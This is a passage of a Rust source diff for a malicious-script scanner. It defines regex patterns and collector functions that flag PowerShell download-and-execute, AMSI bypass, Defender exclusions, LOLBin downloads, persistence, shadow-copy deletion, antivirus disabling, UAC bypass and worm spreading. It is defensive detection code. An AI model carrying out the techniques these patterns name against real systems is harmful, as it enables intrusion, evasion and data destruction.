+    r"onkeydown|onkeyup|keycode\s*==\s*(?:18|115|17|46)"
+);
+re_static!(
+    RE_FODHELPER,
+    r"\b(?:fodhelper|computerdefaults|sdclt|eventvwr)(?:\.exe)?\b"
+);
+re_static!(
+    RE_UAC_REG,
+    r"hkc?u\\+software\\+classes|hkcr:[\\/]"
+);
+re_static!(
+    RE_UAC_TARGET,
+    r"ms-settings|mscfile|\\+shell\\+open\\+command|delegateexecute"
+);
+re_static!(RE_VM_QUERY, r"win32_computersystem|manufacturer|model");
+re_static!(RE_ANTI_DEBUG, r"isdebuggerpresent|checkremotedebuggerpresent");
+re_static!(RE_RUNAS, r"runas\b|verb\s+runas|shell\.execute");
+re_static!(RE_RUNAS_TARGET, r"scriptfullname|%0\b|\.exe\b|\.vbs\b");
+re_static!(
+    RE_VBS_SHELL,
+    r#"(?:createobject|getobject)\s*\(\s*["']?(?:wscript\.shell|shell\.application)|\bwscript\.shell\b|\bshell\.application\b"#
+);
+re_static!(RE_VBS_RUN, r"\.\s*(?:run|exec)\b");
+re_static!(RE_VBS_IE, r"internetexplorer\.application|shell\.application");
+re_static!(
+    RE_VBS_IE_ACTION,
+    r"\.navigate\s*\(|\.document\.(?:documentelement|body|write)|\.run\s*\("
+);
+re_static!(RE_SHELL_DOWNLOAD_TOOL, r"\b(?:wget|curl)\b");
+re_static!(
+    RE_SHELL_REMOTE_EXEC,
+    r#"chmod\s+[+0-7]*[xX]|chmod\s+777|\|\s*(?:(?:ba|da|a|z)?sh|python\d*|perl|ruby|node|php)\b|\b(?:sh|bash|dash|ash|zsh|python\d*|perl|ruby|node|php)\s+/(?:tmp|var/tmp|dev/shm)/\S+|(?:&&|;)\s*/(?:tmp|var/tmp|dev/shm)/\S+|(?:&&|;)\s*(?:ba|da|a|z)?sh\s+[^\s;&|]+|(?:&&|;)\s*\./\S+"#
+);
+re_static!(
+    RE_MASSCAN_CMD,
+    r"masscan\b[^\n]*(?:--range|--ports|--max-rate)|\./masscan\b"
+);
+re_static!(
+    RE_MASSCAN_BRUTE,
+    r"\b(?:brute(?:-?force)?|banner|hydra|medusa|patator|sshpass|found\.ssh)\b"
+);
+re_static!(RE_MASSCAN_PROTO, r"\b(?:ssh|22|banner|brute|found\.ssh)\b");
+re_static!(RE_CONCAT_QUOTE, r#"["'][^"'\n]{1,80}["']\s*(?:\+|&)\s*["']"#);
+re_static!(
+    RE_DYNAMIC_EXEC,
+    r"\b(?:eval\s*\(|execute\s*\(|executeglobal\s*\(|\biex\b|invoke-expression)"
+);
+re_static!(RE_JS_0X, r"_0x[0-9a-fA-F]{4,}");
+re_static!(RE_CREATEOBJECT_REPLACE, r"createobject\s*\(\s*replace\s*\(");
+re_static!(RE_HEX_BLOB, r"[0-9a-fA-F]{2000,}");
+re_static!(RE_CARET_ESCAPE, r"\^[a-z]");
+re_static!(RE_HEX_ESCAPE, r"\\x[0-9a-f]{2}");
+
+const AV_SERVICES: &str = "windefend|windows defender|sense|securityhealthservice|wdnissvc|wuauserv|sharedaccess|mpssvc|mcafee|mcshield|avast|avastsvc|avgsvc|avp|kaspersky|ekrn|eset|nod32|symantec|ccsvchst|avguard|360rp|360sd|360safe|360tray|zhudongfangyu|qqpcmgr";
+const AV_PROCESSES: &str = "msmpeng|msascui|avp|ekrn|ccsvchst|avguard|360tray|qqpcmgr|zhudongfangyu|avastsvc|avgsvc|mcshield";
+
+static RE_AV_DISABLE: LazyLock<Regex> = LazyLock::new(|| {
+    let pattern = format!(
+        r#"\b(?:net|sc(?:\.exe)?)\s+(?:stop|delete)\s+["']?(?:{AV_SERVICES})\b|\bsc(?:\.exe)?\s+config\s+["']?(?:{AV_SERVICES})\b[^\n]{{0,80}}\bstart=\s*disabled\b|\bstop-service\b[^\n]{{0,120}}\b(?:{AV_SERVICES})\b|\bset-service\b[^\n]{{0,120}}\b(?:{AV_SERVICES})\b[^\n]{{0,120}}-startuptype\s+disabled\b|\bset-service\b[^\n]{{0,120}}-startuptype\s+disabled\b[^\n]{{0,120}}\b(?:{AV_SERVICES})\b|\bstop-process\b[^\n]{{0,100}}\b(?:{AV_PROCESSES})\b"#
+    );
+    Regex::new(&pattern).expect("AV disable regex")
+});
+static RE_AV_TASKKILL: LazyLock<Regex> = LazyLock::new(|| {
+    let pattern = format!(r"\b(?:{AV_PROCESSES})\.exe\b");
+    Regex::new(&pattern).expect("AV taskkill regex")
+});
+
+// ---------------------------------------------------------------------------
+// 规则收集器
+// ---------------------------------------------------------------------------
+
+fn scheduled_payload_suspicious(window: &str) -> bool {
+    if RE_SCHEDULED_TEMP.is_match(window) || RE_HAS_HTA.is_match(window) {
+        return true;
+    }
+    if !RE_SCHEDULED_TARGET.is_match(window) {
+        return false;
+    }
+    if RE_SCHEDULED_RISK.is_match(window) {
+        return true;
+    }
+    RE_SCHEDULED_REMOTE_TOOL.is_match(window) && window.contains("http")
+}
+
+fn collect_watchdog(ctx: &Ctx) -> Vec<Hit> {
+    let mut hits = Vec::new();
+    let low = ctx.compact.as_str();
+    if low.contains("goto") && low.contains(':') {
+        let labels: Vec<&str> = RE_WATCHDOG_LABEL
+            .captures_iter(low)
+            .filter_map(|caps| caps.get(1).map(|m| m.as_str()))
+            .collect();
+        if !labels.is_empty() && low.contains("goto") {
+            let targets: Vec<&str> = RE_WATCHDOG_GOTO
+                .captures_iter(low)
+                .filter_map(|caps| caps.get(1).map(|m| m.as_str()))
+                .collect();
+            let has_loop = targets.iter().any(|target| labels.contains(target));
+            if has_loop && RE_WATCHDOG_WAIT.is_match(low) {
+                hits.push(hit("watchdog_loop"));
+            }
+        }
+    }
+    if low.contains("tasklist")
+        && (low.contains("findstr") || low.contains("find "))
+        && RE_WATCHDOG_POLL_FLAG.is_match(low)
+    {
+        hits.push(hit("watchdog_process_poll"));
+    }
+    let watchdog_context = hits
+        .iter()
+        .any(|item| item.id == "watchdog_loop" || item.id == "watchdog_process_poll");
+    if watchdog_context
+        && contains_any(
+            low,
+            &["sc start", "sc create", "sc config", "sc.exe", "net start"],
+        )
+        && (RE_SC_START.is_match(low) || RE_NET_START.is_match(low))
+    {
+        hits.push(hit("watchdog_service_restart"));
+    }
+    hits
+}
+
+fn collect_scheduled_tasks(ctx: &Ctx) -> Vec<Hit> {
+    let mut hits = Vec::new();
+    let low = ctx.compact.as_str();
+    if low.contains("schtasks") {
+        if RE_SCHTASKS_CREATE.is_match(low) {
+            hits.push(hit("schtasks_create"));
+        }
+        if RE_SCHTASKS_SYSTEM.is_match(low) {
+            hits.push(hit("schtasks_system"));
+        }
+        for m in RE_SCHTASKS_TR.find_iter(low) {
+            let tail_raw = window_after(low, m.end(), 360);
+            let tail = first_line(&tail_raw).to_string();
+            let tail = RE_SCHTASKS_TR_SPLIT
+                .split(&tail)
+                .next()
+                .unwrap_or("")
+                .to_string();
+            if scheduled_payload_suspicious(&tail) {
+                hits.push(hit("schtasks_payload"));
+                break;
+            }
+        }
+    }
+    if low.contains("register-scheduledtask") {
+        if RE_REGISTER_TASK.is_match(low) {
+            hits.push(hit("schtasks_create"));
+        }
+        if RE_TASK_USER.is_match(low) {
+            hits.push(hit("schtasks_system"));
+        }
+    }
+    if low.contains("new-scheduledtaskaction") || low.contains("register-scheduledtask") {
+        for m in RE_TASK_ACTION.find_iter(low) {
+            let tail_raw = window_after(low, m.start(), 400);
+            let tail = first_line(&tail_raw);
+            if scheduled_payload_suspicious(tail) {
+                hits.push(hit("schtasks_payload"));
+                break;
+            }
+        }
+    }
+    hits
+}
+
+fn mppreference_disables(window: &str) -> bool {
+    if RE_MP_EXCLUSION.is_match(window) || RE_MP_STRONG.is_match(window) {
+        return true;
+    }
+    for m in RE_MP_DISABLE.find_iter(window) {
+        let tail = window_after(window, m.end(), 24);
+        if !RE_MP_FALSE_TAIL.is_match(tail) {
+            return true;
+        }
+    }
+    false
+}
+
+fn collect_powershell(ctx: &mut Ctx) -> Vec<Hit> {
+    let mut hits = Vec::new();
+    let low = ctx.compact.as_str();
+    let url = if low.contains("http") {
+        RE_URL.find(low).map(|m| m.as_str().to_string())
+    } else {
+        None
+    };
+    if RE_PS_DOWNLOAD_TOKENS.is_match(low) && url.is_some() {
+        hits.push(hit_detail(
+            "ps_download",
+            take_chars(url.as_deref().unwrap_or(""), 60),
+        ));
+    }
+    if (low.contains("iex") || low.contains("invoke-expression")) && RE_IEX.is_match(low) {
+        hits.push(hit("ps_iex"));
+    }
+    if (low.contains("-w")
+        || low.contains("-nop")
+        || low.contains("-ep")
+        || low.contains("executionpolicy")
+        || low.contains("-noninteractive")
+        || low.contains("-noni"))
+        && RE_PS_HIDDEN.is_match(low)
+    {
+        hits.push(hit("ps_hidden"));
+    }
+    if low.contains("frombase64string") {
+        hits.push(hit("ps_frombase64"));
+        let merged = merge_concat_fragments(&ctx.text);
+        let decoded = first_base64_argument(&merged, "frombase64string");
+        queue_decoded(&mut ctx.decoded_texts, decoded);
+    }
+    if low.contains("reflection.assembly") && RE_ASSEMBLY_LOAD.is_match(low) {
+        hits.push(hit("ps_assembly_load"));
+    }
+    if low.contains("amsi") {
+        if low.contains("amsiinitfailed") || low.contains("amsiutils") {
+            hits.push(hit("ps_amsi_bypass"));
+        } else if RE_AMSI_TOKEN.is_match(low) && RE_AMSI_ACTION.is_match(low) {
+            hits.push(hit("ps_amsi_bypass"));
+        }
+    }
+    if !hits.iter().any(|item| item.id == "ps_amsi_bypass")
+        && RE_AMSI_REFLECT_TYPES.is_match(low)
+        && RE_WORD_GETFIELDS.is_match(low)
+        && RE_WORD_NONPUBLIC.is_match(low)
+        && RE_WORD_AMSICTX.is_match(low)
+    {
+        hits.push(hit("ps_amsi_bypass"));
+    }
+    if low.contains("mppreference") {
+        for m in RE_MPPREFERENCE.find_iter(low) {
+            let window = window_after(low, m.start(), 400);
+            if mppreference_disables(window) {
+                hits.push(hit("ps_defender_exclusion"));
+                break;
+            }
+        }
+    }
+    if low.contains("add-type") {
+        hits.push(hit("ps_add_type"));
+        if url.is_some() && RE_PS_DOWNLOAD_TOKENS.is_match(low) {
+            hits.push(hit_detail(
+                "ps_inline_csharp_download",
+                take_chars(url.as_deref().unwrap_or(""), 60),
+            ));
+        }
+    }
+    if low.contains("marshal") {
+        let has_memory = RE_MARSHAL_MEMORY.is_match(low);
+        let has_copy = RE_MARSHAL_COPY.is_match(low);
+        let has_exec = RE_MARSHAL_EXEC.is_match(low);
+        let has_pointer = RE_MARSHAL_PTR.is_match(low);
+        if has_exec && (has_memory || has_copy || has_pointer) {
+            hits.push(hit("ps_marshal_shellcode"));
+        }
+    }
+    if low.contains("-e") {
+        let merged = merge_concat_fragments(&ctx.text);
+        if let Some(caps) = RE_ENCODED_CMD.captures(&merged) {
+            if let Some(blob) = caps.get(1) {
+                hits.push(hit_detail(
+                    "ps_encoded_command",
+                    format!("{} 字符", blob.as_str().chars().count()),
+                ));
+                queue_decoded(&mut ctx.decoded_texts, payload_text(blob.as_str()));
+            }
+        }
+    }
+    hits
+}
+
+fn collect_downloaders(ctx: &Ctx) -> Vec<Hit> {
+    let mut hits = Vec::new();
+    let low = ctx.compact.as_str();
+    let url = if low.contains("http") {
+        RE_URL.find(low).map(|m| m.as_str().to_string())
+    } else {
+        None
+    };
+    let url_text = url.as_deref().unwrap_or("");
+    if low.contains("certutil") {
+        if RE_CERT_URL.is_match(low) && !url_text.is_empty() {
+            hits.push(hit_detail("certutil_download", take_chars(url_text, 60)));
+        } else if RE_CERT_DECODE.is_match(low) {
+            hits.push(hit("lolbin_certutil_decode"));
+        }
+    }
+    if low.contains("bitsadmin") && RE_BITS_TRANSFER.is_match(low) && !url_text.is_empty() {
+        hits.push(hit_detail("bitsadmin_download", take_chars(url_text, 60)));
+    }
+    if low.contains("mshta") && (!url_text.is_empty() || RE_HTA_OR_PROTO.is_match(low)) {
+        hits.push(hit("mshta_remote"));
+    }
+    if low.contains("regsvr32") && (RE_REGSVR_REMOTE.is_match(low) || low.contains("scrobj.dll")) {
+        hits.push(hit("regsvr32_remote"));
+    }
+    if low.contains("msiexec") && !url_text.is_empty() && RE_MSI_REMOTE.is_match(low) {
+        hits.push(hit_detail("msi_remote", take_chars(url_text, 60)));
+    }
+    if RE_HTTP_OBJECT.is_match(low) && RE_HTTP_METHOD.is_match(low) {
+        hits.push(hit("http_object"));
+    }
+    if low.contains("adodb.stream")
+        && (low.contains("savetofile") || low.contains("write"))
+        && RE_STREAM_WRITE.is_match(low)
+        && RE_STREAM_PATH.is_match(low)
+    {
+        hits.push(hit("stream_save"));
+    }
+    let user_writable = RE_USER_WRITABLE.is_match(low);
+    if !url_text.is_empty() && user_writable {
+        for m in RE_URL.find_iter(low) {
+            let window = window_around(low, m.start(), m.end(), 160, 240);
+            if RE_USER_WRITABLE.is_match(window) && RE_DOWNLOAD_ACTION.is_match(window) {
+                hits.push(hit("download_exec_temp"));
+                break;
+            }
+        }
+    }
+    const INTERPRETERS: &[&str] = &[
+        "cmd.exe",
+        "powershell.exe",
+        "pwsh.exe",
+        "wscript.exe",
+        "cscript.exe",
+        "conhost.exe",
+        "rundll32.exe",
+        "regsvr32.exe",
+        "mshta.exe",
+    ];
+    if user_writable {
+        for m in RE_EXEC_PRIMITIVE.find_iter(low) {
+            let window = window_around(low, m.start(), m.end(), 300, 360);
+            if !RE_USER_WRITABLE.is_match(window) {
+                continue;
+            }
+            if let Some(target) = RE_TEMP_TARGET.find_iter(window).find(|tm| {
+                let name = tm.as_str().to_lowercase();
+                !INTERPRETERS.contains(&name.as_str())
+            }) {
+                hits.push(hit_detail("execute_user_temp", target.as_str()));
+                break;
+            }
+        }
+    }
+    if (low.contains(".run")
+        || low.contains("start-process")
+        || low.contains("start /min")
+        || low.contains("start /b"))
+        && (low.contains(", 0")
+            || low.contains(",0")
+            || low.contains("-windowstyle")
+            || low.contains("/min")
+            || low.contains("/b"))
+        && RE_HIDDEN_EXEC_1.is_match(low)
+        && RE_HIDDEN_EXEC_2.is_match(low)
+    {
+        hits.push(hit("hidden_execution"));
+    }
+    hits
+}
+
+fn collect_persistence(ctx: &Ctx) -> Vec<Hit> {
+    let mut hits = Vec::new();
+    let low = ctx.compact.as_str();
+    let writes_registry = RE_REG_WRITE.is_match(low);
+    if low.contains("currentversion") && writes_registry {
+        if let Some(run_key) = RE_RUN_KEY.find(low) {
+            hits.push(hit("persist_run_key"));
+            let near = window_around(low, run_key.start(), run_key.end(), 320, 320);
+            let full_text_script_target = RE_USERS_WRITABLE.is_match(low)
+                && RE_SCRIPT_EXT.is_match(low)
+                && RE_COPY_ACTION.is_match(low);
+            if RE_RUN_KEY_SUSPICIOUS.is_match(near) || full_text_script_target {
+                hits.push(hit("persist_run_key_suspicious"));
+            }
+        }
+    }
+    if low.contains("startup") {
+        if let Some(startup) = RE_STARTUP_PATH.find(low) {
+            if contains_any(low, &["copy", "xcopy", "move", ".lnk"])
+                && RE_STARTUP_ACTION.is_match(low)
+            {
+                hits.push(hit("persist_startup_copy"));
+                if RE_HIDDEN_ATTR.is_match(low) {
+                    hits.push(hit("persist_startup_hidden"));
+                }
+            }
+            let _ = startup;
+        }
+    }
+    if (low.contains("sc create") || low.contains("new-service"))
+        && (low.contains("binpath") || low.contains("binarypathname"))
+        && RE_SC_CREATE.is_match(low)
+        && RE_BINPATH.is_match(low)
+        && RE_SERVICE_SUSPICIOUS.is_match(low)
+    {
+        hits.push(hit("persist_service_create"));
+    }
+    if low.contains("register-wmievent")
+        || low.contains("__eventfilter")
+        || low.contains("commandlineeventconsumer")
+    {
+        hits.push(hit("persist_wmi_event"));
+    }
+    hits
+}
+
+fn collect_destructive(ctx: &Ctx) -> Vec<Hit> {
+    let mut hits = Vec::new();
+    let low = ctx.compact.as_str();
+    if (low.contains("vssadmin") || low.contains("shadowcopy"))
+        && low.contains("delete")
+        && RE_SHADOW_DELETE.is_match(low)
+    {
+        hits.push(hit("destroy_shadow_copies"));
+    }
+    if low.contains("bcdedit") && RE_BCDEDIT_SABOTAGE.is_match(low) {
+        hits.push(hit("destroy_boot_config"));
+    }
+    if low.contains("format ")
+        || low.contains("diskpart")
+        || low.contains("cipher /w")
+        || low.contains("wbadmin")
+    {
+        let diskpart_clean = low.contains("diskpart") && RE_DISKPART_CLEAN.is_match(low);
+        if diskpart_clean || RE_DISK_FORMAT.is_match(low) {
+            hits.push(hit("destroy_disk_format"));
+        }
+    }
+    if contains_any(
+        low,
+        &["deletefolder", "remove-item", "rmdir", "rd ", "rd/", "del ", "erase "],
+    ) {
+        let mut system_hit = false;
+        let mut mass_hit = false;
+        for m in RE_DELETE_CMD.find_iter(low) {
+            let cmd = m.as_str();
+            let raw_segment = window_after(low, m.start(), 220);
+            let segment = RE_SEGMENT_SPLIT
+                .split(raw_segment)
+                .next()
+                .unwrap_or(raw_segment);
+            if matches!(cmd, "del" | "erase" | "rd" | "rmdir") && !RE_RECURSIVE_SWITCH.is_match(segment)
+            {
+                continue;
+            }
+            if cmd == "remove-item" && !segment.contains("-recurse") {
+                continue;
+            }
+            if RE_SYSTEM_DELETE_TARGET.is_match(segment) {
+                system_hit = true;
+            }
+            if RE_WIPE_DELETE_TARGET.is_match(segment) || system_hit {
+                mass_hit = true;
+            }
+            if system_hit && mass_hit {
+                break;
+            }
+        }
+        if system_hit {
+            hits.push(hit("destroy_system_folder"));
+        }
+        if mass_hit {
+            hits.push(hit("destroy_mass_delete"));
+        }
+    }
+    if low.contains("net user") || low.contains("new-localuser") {
+        if RE_ACCOUNT_ADD.is_match(low) {
+            hits.push(hit("account_add"));
+        }
+        if RE_ACCOUNT_PASSWORD.is_match(low) && !RE_ACCOUNT_PASSWORD_FLAG.is_match(low) {
+            hits.push(hit("account_password_set"));
+        }
+    }
+    if low.contains("net localgroup") && RE_LOCALGROUP_ADMIN.is_match(low) {
+        hits.push(hit("account_privilege_add"));
+    }
+    hits
+}
+
+fn collect_defense_evasion(ctx: &Ctx) -> Vec<Hit> {
+    let mut hits = Vec::new();
+    let low = ctx.compact.as_str();
+    if RE_AV_DISABLE.is_match(low) {
+        hits.push(hit("defense_av_disable"));
+    } else if low.contains("taskkill") && RE_AV_TASKKILL.is_match(low) {
+        hits.push(hit("defense_av_disable"));
+    }
+    if (low.contains("reg delete") || low.contains("regdelete"))
+        && low.contains("currentversion")
+        && RE_AV_STOP.is_match(low)
+        && RE_AV_RUN_KEY.is_match(low)
+        && RE_AV_PRODUCT.is_match(low)
+    {
+        hits.push(hit("defense_av_registry_delete"));
+    }
+    if low.contains("netsh") && RE_NETSH_FIREWALL.is_match(low) {
+        hits.push(hit("defense_firewall_disable"));
+    }
+    if low.contains("set-netfirewallprofile") && RE_NETFW_FALSE.is_match(low) {
+        hits.push(hit("defense_firewall_disable"));
+    }
+    if contains_any(
+        low,
+        &[
+            "disabletaskmgr",
+            "disableregistrytools",
+            "disablecmd",
+            "nofolderoptions",
+            "hidefileext",
+            "norun",
+            "nodriveautorun",
+        ],
+    ) && RE_POLICY_SABOTAGE.is_match(low)
+        && RE_POLICY_WRITE.is_match(low)
+    {
+        hits.push(hit("defense_policy_sabotage"));
+    }
+    if (low.contains("wevtutil") || low.contains("clear-eventlog"))
+        && RE_WEVTUTIL_CLEAR.is_match(low)
+    {
+        hits.push(hit("defense_wevtutil_clear"));
+    }
+    if low.contains("taskkill") {
+        let mut critical: Vec<&str> = RE_TASKKILL_CRITICAL
+            .captures_iter(low)
+            .filter_map(|caps| caps.get(1).map(|m| m.as_str()))
+            .collect();
+        critical.sort_unstable();
+        critical.dedup();
+        if critical.len() >= 2 {
+            hits.push(hit_detail(
+                "defense_process_kill_critical",
+                format!("{} 个系统进程", critical.len()),
+            ));
+        }
+    }
+    if (low.contains("attrib") || low.contains("setfileattr"))
+        && RE_ATTR_HIDDEN.is_match(low)
+    {
+        hits.push(hit("hidden_files_attr"));
+    }
+    hits
+}
+
+fn collect_worm(ctx: &Ctx) -> Vec<Hit> {
+    let mut hits = Vec::new();
+    let low = ctx.compact.as_str();
+    if low.contains("outlook.application")
+        && RE_OUTLOOK_RECIPIENTS.is_match(low)
+        && RE_OUTLOOK_SEND.is_match(low)
+    {
+        hits.push(hit("email_worm_outlook"));
+    }
+    let has_self_ref_tokens =
+        low.contains("scriptfullname") || low.contains("scriptname") || low.contains("%0") || low.contains("myinvocation");
+    let self_ref = if has_self_ref_tokens { RE_SELF_REF.find(low) } else { None };
+    let has_copy_tokens = contains_any(
+        low,
+        &[".copy", "filecopy", "copyfile", "readall", "getfile"],
+    );
+    let copy_self = if has_copy_tokens { RE_COPY_SELF.find(low) } else { None };
+    let infect = if low.contains("opentextfile") || low.contains("createfile") || low.contains("write") {
+        RE_INFECT.find(low)
+    } else {
+        None
+    };
+    let ext_filter = if self_ref.is_some() || copy_self.is_some() {
+        RE_WORM_EXT_FILTER.find(low)
+    } else {
+        None
+    };
+    let copy_self_evidence = RE_COPY_SELF_EVIDENCE.find(low);
+    let script_ext_write = RE_SCRIPT_EXT_WRITE.find(low);
+    if self_ref.is_some()
+        && copy_self_evidence.is_some()
+        && (infect.is_some() || ext_filter.is_some() || script_ext_write.is_some())
+    {
+        hits.push(hit("worm_self_replication"));
+    }
+    if contains_any(low, &[".drives", "drivetype", "get-psdrive", "driveletter"])
+        && RE_DRIVE_SPREAD.is_match(low)
+        && (copy_self.is_some() || low.contains("copyfile") || low.contains(".copy ") || low.contains("write"))
+        && RE_DRIVE_ROOT.is_match(low)
+    {
+        hits.push(hit("worm_drive_spread"));
+    }
+    // 文件感染必须能证明「读写的源是脚本自身」，普通脚本生成 .vbs 不再误报。
+    if (low.contains("opentextfile") || low.contains("openfile"))
+        && self_ref.is_some()
+        && RE_WORM_FILE_WRITE.is_match(low)
+    {
+        hits.push(hit("worm_file_infection"));
+    }
+    if low.contains("script.ini") && low.contains("mirc") && RE_MIRC_DCC.is_match(low) {
+        hits.push(hit("worm_mirc_spread"));
+    }
+    if low.contains("autorun.inf") && RE_AUTORUN_MARKER.is_match(low) {
+        hits.push(hit("worm_autorun_inf"));
+    }
+    if (low.contains("classes\\") || low.contains("shell\\open") || low.contains("hkcr"))
+        && RE_ASSOC_PROGID.is_match(low)
+        && RE_ASSOC_COMMAND.is_match(low)
+        && RE_REG_WRITE.is_match(low)
+    {
+        hits.push(hit("file_association_hijack"));
+    }
+    if ctx.kind == "bat" && low.contains("echo") {
+        let mut writes = 0usize;
+        for m in RE_BAT_ECHO_WRITE.find_iter(low) {
+            if RE_BAT_ECHO_MALICIOUS.is_match(m.as_str()) {
+                writes += 1;
+            }
+        }
+        if writes >= 2 {
+            hits.push(hit_detail("script_writes_script", format!("{writes} 处")));
+        }
+    }
+    hits
+}
+
+fn collect_browser(ctx: &Ctx) -> Vec<Hit> {
+    let mut hits = Vec::new();
+    let low = ctx.compact.as_str();
+    if low.contains("window.open") || low.contains("openwindow") {
+        let popups = low.matches("window.open").count()
+            + RE_OPENWINDOW.find_iter(low).count();
+        let favorite = low.contains("addfavorite");
+        let keyboard = RE_BROWSER_KEYBOARD.is_match(low);
+        let onunload = low.contains("onunload");
+        if popups >= 3 && (favorite || keyboard || onunload) {
+            hits.push(hit_detail("browser_prank", format!("window.open/openWindow x{popups}")));
+        }
+        if popups >= 3 {
+            hits.push(hit_detail("browser_popup_storm", format!("window.open/openWindow x{popups}")));
+        }
+        if keyboard {
+            hits.push(hit("browser_key_intercept"));
+        }
+        if favorite {
+            hits.push(hit("browser_favorite"));
+        }
+    }
+    hits
+}
+
+fn collect_misc(ctx: &Ctx) -> Vec<Hit> {
+    let mut hits = Vec::new();
+    let low = ctx.compact.as_str();
+    if contains_any(low, &["fodhelper", "computerdefaults", "sdclt", "eventvwr"]) {
+        for m in RE_FODHELPER.find_iter(low) {
+            let window = window_around(low, m.start(), m.end(), 500, 500);
+            if RE_UAC_REG.is_match(window) && RE_UAC_TARGET.is_match(window) {
+                hits.push(hit("uac_bypass_fodhelper"));
+                break;
+            }
+        }
+    }
+    if contains_any(low, &["vmware", "virtualbox", "qemu", "hyper-v", "vbox"])
+        && RE_VM_QUERY.is_match(low)
+    {
+        hits.push(hit("vm_detect"));
+    }
+    if (low.contains("debugger") || low.contains("isdebuggerpresent"))
+        && RE_ANTI_DEBUG.is_match(low)
+    {
+        hits.push(hit("anti_debug"));
+    }
+    if low.contains("runas")
+        && RE_RUNAS.is_match(low)
+        && RE_RUNAS_TARGET.is_match(low)
+    {
+        hits.push(hit("elevation_request"));
+    }
+    hits
+}
+
+fn collect_vbs(ctx: &Ctx) -> Vec<Hit> {
+    let mut hits = Vec::new();
+    let low = ctx.compact.as_str();
+    let shell = RE_VBS_SHELL.is_match(low);
+    let run = RE_VBS_RUN.is_match(low);
+    if shell && run {
+        hits.push(hit("vbs_shell_run"));
+    }
+    if RE_VBS_IE.is_match(low) && RE_VBS_IE_ACTION.is_match(low) {
+        hits.push(hit("vbs_ie_auto"));
+    }
+    hits
+}
+
+fn collect_shell(ctx: &Ctx) -> Vec<Hit> {
+    let mut hits = Vec::new();
+    let low = ctx.compact.as_str();
+    if !(low.trim_start().starts_with("#!")
+        || low.contains("wget ")
+        || low.contains("curl "))
+    {
+        return hits;
+    }
+    if RE_SHELL_DOWNLOAD_TOOL.is_match(low)
+        && RE_URL.is_match(low)
+        && RE_SHELL_REMOTE_EXEC.is_match(low)
+    {
+        hits.push(hit("shell_remote_pipe"));
+    }
+    if low.contains("masscan")
+        && RE_MASSCAN_CMD.is_match(low)
+        && RE_MASSCAN_BRUTE.is_match(low)
+        && RE_MASSCAN_PROTO.is_match(low)
+    {
+        hits.push(hit("shell_masscan_bruteforce"));
+    }
+    hits
+}
+
+fn collect_obfuscation(ctx: &mut Ctx) -> Vec<Hit> {
+    let mut hits = Vec::new();
+    let blobs = ctx.b64_blobs.clone();
+    if !blobs.is_empty() {
+        let total: usize = blobs.iter().map(String::len).sum();
+        let longest = blobs.iter().map(String::len).max().unwrap_or(0);
+        if longest >= 1500 || (blobs.len() >= 2 && total >= 2000) {
+            hits.push(hit_detail(
+                "obf_base64_long",
+                format!("{} 块 / 共 {} 字符", blobs.len(), total),
+            ));
+        }
+        let mut decoded_pe = false;
+        let mut decoded_script = false;
+        for blob in blobs.iter().take(8) {
+            let raw = decode_base64(blob);
+            if raw.is_empty() {
+                continue;
+            }
+            if raw.len() >= 2 && raw[0] == b'M' && raw[1] == b'Z' {
+                decoded_pe = true;
+                break;
+            }
+            let payload = payload_text(blob);
+            if !payload.is_empty()
+                && payload != ctx.text
+                && has_script_payload_tokens(&payload)
+            {
+                decoded_script = true;
+                queue_decoded(&mut ctx.decoded_texts, payload);
+            }
+        }
+        if decoded_pe {
+            hits.push(hit_detail("obf_base64_pe", "解码后以 MZ 开头"));
+        }
+        if decoded_script {
+            hits.push(hit("obf_base64_script"));
+        }
+    }
+
+    let mut chr_count = 0usize;
+    if ctx.rule.contains("chr") {
+        chr_count = nontrivial_chr_count(&ctx.rule);
+    }
+    if chr_count >= 20 {
+        hits.push(hit_detail(
+            "obf_chr_build",
+            format!("{chr_count} 次非常规字符码拼接"),
+        ));
+    }
+
+    if ctx.low.len() >= 2000 && (ctx.low.contains('=') || ctx.low.contains("dim ")) {
+        let stats = line_stats(&ctx.text);
+        if stats.lines >= 150
+            && stats.assign >= 0.55
+            && stats.assigned >= 80
+            && !hits.iter().any(|item| item.id == "obf_assignment_swarm")
+        {
+            hits.push(hit_detail(
+                "obf_assignment_swarm",
+                format!(
+                    "{} 行中 {:.0}% 为赋值行、{} 个变量",
+                    stats.lines,
+                    stats.assign * 100.0,
+                    stats.assigned
+                ),
+            ));
+        }
+        if stats.lines >= 150 && stats.concat >= 0.10 {
+            hits.push(hit_detail(
+                "obf_string_concat",
+                format!("{:.0}% 的行含字符串拼接", stats.concat * 100.0),
+            ));
+        }
+        if stats.lines >= 150
+            && stats.assign >= 0.70
+            && stats.assigned >= 80
+            && stats.random_assigned as f64 / stats.assigned.max(1) as f64 >= 0.60
+        {
+            hits.push(hit_detail(
+                "obf_var_random",
+                format!(
+                    "{}/{} 个赋值变量名呈随机特征",
+                    stats.random_assigned, stats.assigned
+                ),
+            ));
+        }
+    }
+    if !hits.iter().any(|item| item.id == "obf_string_concat")
+        && (ctx.rule.contains('"') || ctx.rule.contains('\''))
+    {
+        let concat_count = RE_CONCAT_QUOTE.find_iter(&ctx.rule).count();
+        if concat_count >= 20 {
+            hits.push(hit_detail(
+                "obf_string_concat",
+                format!("{concat_count} 处字符串拼接"),
+            ));
+        } else if concat_count >= 6 && (ctx.kind == "vbs" || ctx.kind == "js") {
+            hits.push(hit_detail(
+                "obf_string_concat",
+                format!("{concat_count} 处字符串拼接"),
+            ));
+        }
+    }
+
+    let dynamic_exec = if contains_any(
+        &ctx.rule,
+        &["eval", "execute", "executeglobal", "iex", "invoke-expression"],
+    ) {
+        RE_DYNAMIC_EXEC.is_match(&ctx.rule)
+    } else {
+        false
+    };
+    let constructed = !blobs.is_empty()
+        || chr_count >= 8
+        || hits.iter().any(|item| {
+            matches!(
+                item.id,
+                "obf_assignment_swarm"
+                    | "obf_string_concat"
+                    | "obf_var_random"
+                    | "obf_noise_padding"
+            )
+        });
+    if dynamic_exec && constructed {
+        hits.push(hit("obf_dynamic_exec"));
+    }
+    let total_blob_len: usize = blobs.iter().map(String::len).sum();
+    if dynamic_exec && !blobs.is_empty() && total_blob_len >= 10000 {
+        hits.push(hit_detail(
+            "obf_nested_b64_eval",
+            format!("共 {total_blob_len} 字符 Base64"),
+        ));
+    }
+    if RE_JS_0X.find_iter(&ctx.text).count() >= 20
+        && (ctx.rule.contains("while(!![])")
+            || ctx.rule.contains("while (!![])")
+            || ctx.rule.contains("parseint("))
+    {
+        hits.push(hit("js_obfuscator_io"));
+    }
